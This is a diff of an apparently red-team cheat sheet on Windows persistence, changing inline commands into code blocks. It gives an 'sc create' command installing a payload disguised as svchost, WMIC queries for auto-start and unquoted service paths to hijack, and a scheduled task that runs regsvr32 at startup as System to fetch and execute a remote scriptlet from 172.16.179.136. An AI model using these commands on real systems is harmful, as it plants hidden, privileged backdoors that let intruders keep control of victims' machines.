@@ -50,13 +50,18 @@ This technique involves setting the first character of the key name to a null (0
 **Creating a New Service:**
 
 Drop the payload to a path such as `C:\Windows\System32\` and execute the following command:
-`sc create [Service Name] binPath= "[C:\Windows\System32\svchst.exe]" DisplayName= "[svchost.exe]" start= auto`
+
+```
+sc create [Service Name] binPath= "[C:\Windows\System32\svchst.exe]" DisplayName= "[svchost.exe]" start= auto
+```
 
 **Replacing Executable of Existing Service:**
 
 Find the location of all auto-starting services:
 
-`wmic service get name,displayname,pathname,starmode | findstr /i "auto"`
+```
+wmic service get name,displayname,pathname,starmode | findstr /i "auto"
+```
 
 **DLL Injection:**
 
@@ -66,7 +71,9 @@ Similar to DLL injection, this method will load the backdoor rather than the int
 
 Find services registered with an unquoted path:
 
-`wmic service get name,displayname,pathname,starmode | findstr /i "auto" | findstr /i /v """`
+```
+wmic service get name,displayname,pathname,starmode | findstr /i "auto" | findstr /i /v """
+```
 
 
 ## Adding Local Admin ##
@@ -76,7 +83,9 @@ Find services registered with an unquoted path:
 ## DACLs/Domain Users ##
 ## Scheduled Tasks ##
 
-`schtasks /create /tn callback /tr "regsvr32 /s /n /u /i:http://172.16.179.136:80/a scrobj.dll" /sc onstart /ru System` 
+```
+schtasks /create /tn callback /tr "regsvr32 /s /n /u /i:http://172.16.179.136:80/a scrobj.dll" /sc onstart /ru System
+``` 
 
 ***
 
